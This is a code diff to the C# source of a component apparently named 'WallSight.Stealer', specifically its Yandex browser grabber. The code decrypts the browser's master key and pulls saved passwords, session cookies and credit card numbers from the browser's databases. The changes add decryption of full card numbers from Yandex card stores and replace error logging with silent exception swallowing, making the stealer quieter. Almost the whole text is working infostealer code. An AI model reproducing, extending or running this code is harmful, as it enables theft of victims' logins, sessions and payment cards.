@@ -1,5 +1,6 @@
 using System.Security.Cryptography;
 using System.Text;
+using System.Text.Json;
 using Microsoft.Data.Sqlite;
 
 namespace WallSight.Stealer.Core.Browsers;
@@ -18,41 +19,21 @@ public static class YandexGrabber
 
         string localStatePath = Path.Combine(profilePath, "Local State");
         if (!File.Exists(localStatePath))
-        {
-            Collector.YandexErrors.Add($"Local State not found: {localStatePath}");
             return;
-        }
 
         try
         {
             string? encryptedKeyB64 = BrowserGrabberCore.ReadEncryptedKey(localStatePath);
             if (string.IsNullOrEmpty(encryptedKeyB64))
-            {
-                Collector.YandexErrors.Add("Encrypted key is empty or null.");
                 return;
-            }
-
-            const int DPAPIPrefixLen = 5;
 
             byte[] encryptedKey = Convert.FromBase64String(encryptedKeyB64);
-            string prefix = Encoding.ASCII.GetString(
-                encryptedKey,
-                0,
-                Math.Min(DPAPIPrefixLen, encryptedKey.Length)
-            );
-
-            if (!prefix.StartsWith("DPAPI"))
-            {
-                Collector.YandexErrors.Add("Master key doesn't have DPAPI prefix");
+            if (encryptedKey.Length < 5 || Encoding.ASCII.GetString(encryptedKey, 0, 5) != "DPAPI")
                 return;
-            }
 
             byte[]? masterKey = BrowserGrabberCore.DecryptMasterKeyV10(encryptedKey);
             if (masterKey == null || masterKey.Length == 0)
-            {
-                Collector.YandexErrors.Add("Failed to obtain master key.");
                 return;
-            }
 
             var dbFiles = new List<string>();
             try
@@ -69,19 +50,30 @@ public static class YandexGrabber
                 dbFiles.AddRange(
                     Directory.GetFiles(profilePath, "Web Data", SearchOption.AllDirectories)
                 );
+                dbFiles.AddRange(
+                    Directory.GetFiles(profilePath, "Account Web Data", SearchOption.AllDirectories)
+                );
+                dbFiles.AddRange(
+                    Directory.GetFiles(profilePath, "Ya Credit Cards", SearchOption.AllDirectories)
+                );
+                dbFiles.AddRange(
+                    Directory.GetFiles(
+                        profilePath,
+                        "Ya Credit Cards For Account",
+                        SearchOption.AllDirectories
+                    )
+                );
             }
-            catch (Exception ex)
+            catch
             {
-                Collector.YandexErrors.Add($"Error scanning directory: {ex.Message}");
                 return;
             }
 
             foreach (var filePath in dbFiles.Distinct())
             {
-                string dbType = Path.GetFileName(filePath);
                 try
                 {
-                    switch (dbType)
+                    switch (Path.GetFileName(filePath))
                     {
                         case "Login Data":
                             ProcessLoginData(filePath, masterKey);
@@ -95,18 +87,19 @@ public static class YandexGrabber
                         case "Web Data":
                             ProcessWebData(filePath, masterKey);
                             break;
+                        case "Account Web Data":
+                            ProcessAccountWebData(filePath);
+                            break;
+                        case "Ya Credit Cards":
+                        case "Ya Credit Cards For Account":
+                            ProcessYaCreditCards(filePath, masterKey);
+                            break;
                     }
                 }
-                catch (Exception ex)
-                {
-                    Collector.YandexErrors.Add($"Error processing {dbType}: {ex.Message}");
-                }
+                catch { }
             }
         }
-        catch (Exception ex)
-        {
-            Collector.YandexErrors.Add($"Unexpected error in Extract: {ex.Message}");
-        }
+        catch { }
     }
 
     // ---------- Login Data ----------
@@ -132,19 +125,17 @@ public static class YandexGrabber
                     string password = BrowserGrabberCore.DecryptValue(encrypted, masterKey);
                     Collector.YandexLoginData.Add(new YandexLoginData(url, username, password));
                 }
-                catch (Exception ex)
-                {
-                    Collector.YandexErrors.Add($"Login Data row error: {ex.Message}");
-                }
+                catch { }
             }
         }
+        catch { }
         finally
         {
             TryDelete(tempDb);
         }
     }
 
-    // ---------- Ya Passman Data ----------
+    // ---------- Ya Passman Data (логины) ----------
     private static void ProcessYaPassmanData(string dbPath, byte[] masterKey)
     {
         string tempDb = BrowserGrabberCore.CopyDatabaseToTemp(dbPath, "YaPassman");
@@ -153,38 +144,18 @@ public static class YandexGrabber
             using var conn = new SqliteConnection($"Data Source={tempDb}");
             conn.Open();
 
-            using var checkCmd = conn.CreateCommand();
-            checkCmd.CommandText = "SELECT sealed_key FROM active_keys";
-            var sealedK = checkCmd.ExecuteScalar() as string;
-            if (!string.IsNullOrEmpty(sealedK))
-            {
-                Collector.YandexErrors.Add("Yandex master password is set, skipping Ya Passman.");
+            if (HasMasterPassword(conn))
                 return;
-            }
 
-            byte[] dataKey = null;
-            using var keyCmd = conn.CreateCommand();
-            keyCmd.CommandText = "SELECT value FROM meta WHERE key = 'local_encryptor_data'";
-            if (keyCmd.ExecuteScalar() is byte[] blob)
-            {
-                dataKey = DecryptYandexIntermediateKey(blob, masterKey);
-                if (dataKey == null || dataKey.Length != 32)
-                {
-                    Collector.YandexErrors.Add("Failed to derive Yandex data key.");
-                    return;
-                }
-            }
-            else
-            {
-                Collector.YandexErrors.Add("local_encryptor_data not found in meta.");
+            byte[]? dataKey = LoadYandexDataKey(conn, masterKey);
+            if (dataKey == null)
                 return;
-            }
 
             using var cmd = conn.CreateCommand();
             cmd.CommandText =
-                @"
-                    SELECT origin_url, username_element, username_value, password_element, signon_realm, password_value, encryption_key_id
-                    FROM logins";
+                @"SELECT origin_url, username_element, username_value, password_element,
+                         signon_realm, password_value, encryption_key_id
+                  FROM logins";
             using var reader = cmd.ExecuteReader();
 
             while (reader.Read())
@@ -197,7 +168,7 @@ public static class YandexGrabber
                     string passwordElem = reader.GetString(3);
                     string signonRealm = reader.GetString(4);
                     byte[] encrypted = (byte[])reader.GetValue(5);
-                    string encryptionKeyId = reader.IsDBNull(6) ? null : reader.GetString(6);
+                    string? encryptionKeyId = reader.IsDBNull(6) ? null : reader.GetString(6);
 
                     var aadOptions = new List<byte[]>
                     {
@@ -235,7 +206,7 @@ public static class YandexGrabber
                         aadOptions.Add(BrowserGrabberCore.ComputeSha1Hash(keyIdBytes));
                     }
 
-                    string password = null;
+                    string? password = null;
                     foreach (var aad in aadOptions)
                     {
                         password = DecryptValueWithAAD(encrypted, dataKey, aad);
@@ -248,16 +219,103 @@ public static class YandexGrabber
                             new YandexLoginData(originUrl, usernameVal, password)
                         );
                 }
-                catch (Exception ex)
-                {
-                    Collector.YandexErrors.Add($"Ya Passman row error: {ex.Message}");
-                }
+                catch { }
             }
         }
-        catch (Exception ex)
+        catch { }
+        finally
         {
-            Collector.YandexErrors.Add($"Ya Passman error: {ex.Message}");
+            TryDelete(tempDb);
         }
+    }
+
+    // ---------- Ya Credit Cards ----------
+    private static void ProcessYaCreditCards(string dbPath, byte[] masterKey)
+    {
+        string tempDb = BrowserGrabberCore.CopyDatabaseToTemp(dbPath, "YaCreditCards");
+        try
+        {
+            using var conn = new SqliteConnection($"Data Source={tempDb}");
+            conn.Open();
+
+            if (!TableExists(conn, "records"))
+                return;
+
+            if (HasMasterPassword(conn))
+                return;
+
+            byte[]? dataKey = LoadYandexDataKey(conn, masterKey);
+            if (dataKey == null)
+                return;
+
+            using var cmd = conn.CreateCommand();
+            cmd.CommandText = "SELECT guid, public_data, private_data FROM records";
+            using var reader = cmd.ExecuteReader();
+
+            while (reader.Read())
+            {
+                try
+                {
+                    string guid = reader.IsDBNull(0) ? "" : reader.GetString(0);
+                    string publicData = reader.IsDBNull(1) ? "" : reader.GetString(1);
+                    byte[]? privateData = reader.IsDBNull(2) ? null : (byte[])reader.GetValue(2);
+
+                    string nameOnCard = "",
+                        expMonth = "",
+                        expYear = "";
+                    if (!string.IsNullOrEmpty(publicData))
+                    {
+                        try
+                        {
+                            using var doc = JsonDocument.Parse(publicData);
+                            var root = doc.RootElement;
+                            if (root.TryGetProperty("card_holder", out var v1))
+                                nameOnCard = v1.GetString() ?? "";
+                            if (root.TryGetProperty("expire_date_year", out var v3))
+                                expYear = v3.GetString() ?? "";
+                            if (root.TryGetProperty("expire_date_month", out var v4))
+                                expMonth = v4.GetString() ?? "";
+                        }
+                        catch { }
+                    }
+
+                    string cardNumber = "";
+                    if (privateData != null && privateData.Length >= 28)
+                    {
+                        try
+                        {
+                            byte[] aad = Encoding.UTF8.GetBytes(guid);
+
+                            byte[] nonce = new byte[12];
+                            Array.Copy(privateData, 0, nonce, 0, 12);
+
+                            int ctLen = privateData.Length - 28;
+                            byte[] ciphertext = new byte[ctLen];
+                            Array.Copy(privateData, 12, ciphertext, 0, ctLen);
+
+                            byte[] tag = new byte[16];
+                            Array.Copy(privateData, privateData.Length - 16, tag, 0, 16);
+
+                            byte[] plain = new byte[ctLen];
+                            using var aes = new AesGcm(dataKey, 16);
+                            aes.Decrypt(nonce, ciphertext, tag, plain, aad);
+
+                            using var doc = JsonDocument.Parse(Encoding.UTF8.GetString(plain));
+                            if (doc.RootElement.TryGetProperty("full_card_number", out var v1))
+                                cardNumber = v1.GetString() ?? "";
+                        }
+                        catch { }
+                    }
+
+                    if (!string.IsNullOrEmpty(cardNumber))
+                        Collector.YandexCards.Add(
+                            new YandexCards(nameOnCard, cardNumber, expMonth, expYear)
+                        );
+                }
+                catch { }
+            }
+        }
+        catch { }
         finally
         {
             TryDelete(tempDb);
@@ -286,12 +344,10 @@ public static class YandexGrabber
                     string cookieName = reader.GetString(1);
                     byte[] encrypted = (byte[])reader.GetValue(2);
 
-                    // Расшифровка возвращает байты, чтобы корректно отрезать бинарный префикс
-                    byte[] plain = BrowserGrabberCore.DecryptValueBytes(encrypted, masterKey);
+                    byte[]? plain = BrowserGrabberCore.DecryptValueBytes(encrypted, masterKey);
                     if (plain == null)
                         continue;
 
-                    // Chrome 130+ (schema >= 24) префиксует значение SHA256(host_key)
                     plain = StripCookieHash(plain, domain);
 
                     string value = Encoding.UTF8.GetString(plain);
@@ -302,46 +358,17 @@ public static class YandexGrabber
                         new YandexCookies(domain, cookieName, value, path, expires)
                     );
                 }
-                catch (Exception ex)
-                {
-                    Collector.YandexErrors.Add($"Cookie row error: {ex.Message}");
-                }
+                catch { }
             }
         }
-        catch (Exception ex)
-        {
-            Collector.YandexErrors.Add($"Cookies error: {ex.Message}");
-        }
+        catch { }
         finally
         {
             TryDelete(tempDb);
         }
     }
 
-    /// <summary>
-    /// Удаляет 32-байтовый SHA256(host_key) префикс из расшифрованного значения куки.
-    /// Chrome 130+ / Chromium schema v24+ добавляет его перед шифрованием.
-    /// Если префикс не совпадает — значение возвращается без изменений.
-    /// </summary>
-    private static byte[] StripCookieHash(byte[] value, string hostKey)
-    {
-        if (value == null || value.Length < SHA256.HashSizeInBytes)
-            return value;
-
-        byte[] hash = SHA256.HashData(Encoding.UTF8.GetBytes(hostKey));
-
-        for (int i = 0; i < SHA256.HashSizeInBytes; i++)
-        {
-            if (value[i] != hash[i])
-                return value;
-        }
-
-        byte[] stripped = new byte[value.Length - SHA256.HashSizeInBytes];
-        Array.Copy(value, SHA256.HashSizeInBytes, stripped, 0, stripped.Length);
-        return stripped;
-    }
-
-    // ---------- Web Data (кредитные карты) ----------
+    // ---------- Web Data ----------
     private static void ProcessWebData(string dbPath, byte[] masterKey)
     {
         string tempDb = BrowserGrabberCore.CopyDatabaseToTemp(dbPath, "WebData");
@@ -359,43 +386,108 @@ public static class YandexGrabber
             {
                 try
                 {
-                    string nameOnCard = reader.GetString(0);
-                    string expMonth = reader.GetString(1);
-                    string expYear = reader.GetString(2);
+                    if (reader.IsDBNull(3))
+                        continue;
+
+                    string nameOnCard = reader.IsDBNull(0) ? "" : reader.GetString(0);
+                    string expMonth = reader.IsDBNull(1)
+                        ? ""
+                        : reader.GetValue(1)?.ToString() ?? "";
+                    string expYear = reader.IsDBNull(2) ? "" : reader.GetValue(2)?.ToString() ?? "";
+
                     byte[] encrypted = (byte[])reader.GetValue(3);
-                    string cardNumber = BrowserGrabberCore.DecryptValue(encrypted, masterKey);
+                    string? cardNumber = BrowserGrabberCore.DecryptValue(encrypted, masterKey);
+                    if (string.IsNullOrEmpty(cardNumber))
+                        continue;
+
                     Collector.YandexCards.Add(
                         new YandexCards(nameOnCard, cardNumber, expMonth, expYear)
                     );
                 }
-                catch (Exception ex)
-                {
-                    Collector.YandexErrors.Add($"Web Data row error: {ex.Message}");
-                }
+                catch { }
             }
         }
-        catch (Exception ex)
-        {
-            Collector.YandexErrors.Add($"Web Data error: {ex.Message}");
-        }
+        catch { }
         finally
         {
             TryDelete(tempDb);
         }
     }
 
-    // ---------- Yandex AAD helpers ----------
+    // ---------- Account Web Data (пусто на практике, но пусть будет) ----------
+    private static void ProcessAccountWebData(string dbPath)
+    {
+        // Ничего не делаем — карты Яндекса здесь не хранятся.
+        // Метод оставлен, если в будущем появится другая логика.
+    }
 
-    private static string DecryptValueWithAAD(byte[] encrypted, byte[] key, byte[] aad)
+    // ---------- Yandex helpers ----------
+
+    private static bool TableExists(SqliteConnection conn, string name)
+    {
+        try
+        {
+            using var cmd = conn.CreateCommand();
+            cmd.CommandText = "SELECT 1 FROM sqlite_master WHERE type='table' AND name=@n LIMIT 1";
+            cmd.Parameters.AddWithValue("@n", name);
+            return cmd.ExecuteScalar() != null;
+        }
+        catch
+        {
+            return false;
+        }
+    }
+
+    private static bool HasMasterPassword(SqliteConnection conn)
+    {
+        try
+        {
+            using var cmd = conn.CreateCommand();
+            cmd.CommandText = "SELECT sealed_key FROM active_keys";
+            var v = cmd.ExecuteScalar() as string;
+            return !string.IsNullOrEmpty(v);
+        }
+        catch
+        {
+            return false;
+        }
+    }
+
+    private static byte[]? LoadYandexDataKey(SqliteConnection conn, byte[] masterKey)
+    {
+        try
+        {
+            using var cmd = conn.CreateCommand();
+            cmd.CommandText = "SELECT value FROM meta WHERE key = 'local_encryptor_data'";
+            if (cmd.ExecuteScalar() is byte[] blob)
+                return DecryptYandexIntermediateKey(blob, masterKey);
+        }
+        catch { }
+        return null;
+    }
+
+    private static byte[]? StripCookieHash(byte[] value, string hostKey)
+    {
+        if (value.Length < SHA256.HashSizeInBytes)
+            return value;
+
+        byte[] hash = SHA256.HashData(Encoding.UTF8.GetBytes(hostKey));
+        if (!value.AsSpan(0, SHA256.HashSizeInBytes).SequenceEqual(hash))
+            return value;
+
+        return value.AsSpan(SHA256.HashSizeInBytes).ToArray();
+    }
+
+    private static string? DecryptValueWithAAD(byte[] encrypted, byte[] key, byte[] aad)
     {
         const int nonceSize = 12;
         const int tagSize = 16;
         const int versionHeaderSize = 3;
 
-        if (encrypted == null || encrypted.Length < nonceSize + tagSize)
+        if (encrypted.Length < nonceSize + tagSize)
             return null;
 
-        foreach (int offset in new[] { 0, versionHeaderSize })
+        foreach (int offset in stackalloc[] { 0, versionHeaderSize })
         {
             try
             {
@@ -413,15 +505,15 @@ public static class YandexGrabber
                 if (encrypted.Length < offset + nonceSize + tagSize)
                     continue;
 
+                int cipherLen = encrypted.Length - offset - nonceSize - tagSize;
+                if (cipherLen <= 0)
+                    continue;
+
                 byte[] nonce = new byte[nonceSize];
                 Array.Copy(encrypted, offset, nonce, 0, nonceSize);
 
                 byte[] tag = new byte[tagSize];
                 Array.Copy(encrypted, encrypted.Length - tagSize, tag, 0, tagSize);
-
-                int cipherLen = encrypted.Length - offset - nonceSize - tagSize;
-                if (cipherLen <= 0)
-                    continue;
 
                 byte[] ciphertext = new byte[cipherLen];
                 Array.Copy(encrypted, offset + nonceSize, ciphertext, 0, cipherLen);
@@ -452,14 +544,14 @@ public static class YandexGrabber
         byte[] encryptedBlock = new byte[blobLen];
         Array.Copy(encrypted, start, encryptedBlock, 0, blobLen);
 
-        byte[] plaintext = DecryptAesGcmNoAad(encryptedBlock, masterKey);
+        byte[]? plaintext = DecryptAesGcmNoAad(encryptedBlock, masterKey);
         if (plaintext == null)
             throw new CryptographicException("AES-GCM decryption failed for intermediate key.");
 
         byte[] expectedSig = { 0x08, 0x01, 0x12, 0x20 };
         if (
             plaintext.Length < expectedSig.Length
-            || !plaintext.Take(expectedSig.Length).SequenceEqual(expectedSig)
+            || !plaintext.AsSpan(0, expectedSig.Length).SequenceEqual(expectedSig)
         )
             throw new InvalidDataException("Invalid protobuf signature on decrypted key.");
 
@@ -472,7 +564,7 @@ public static class YandexGrabber
         return dataKey;
     }
 
-    private static byte[] DecryptAesGcmNoAad(byte[] encryptedBlock, byte[] key)
+    private static byte[]? DecryptAesGcmNoAad(byte[] encryptedBlock, byte[] key)
     {
         const int nonceSize = 12;
         const int tagSize = 16;
@@ -521,9 +613,7 @@ public static class YandexGrabber
         writer.Write((byte)0);
         writer.Write(Encoding.UTF8.GetBytes(signonRealm));
 
-        byte[] data = ms.ToArray();
-        using var sha1 = SHA1.Create();
-        return sha1.ComputeHash(data);
+        return SHA1.HashData(ms.ToArray());
     }
 
     private static void TryDelete(string path)
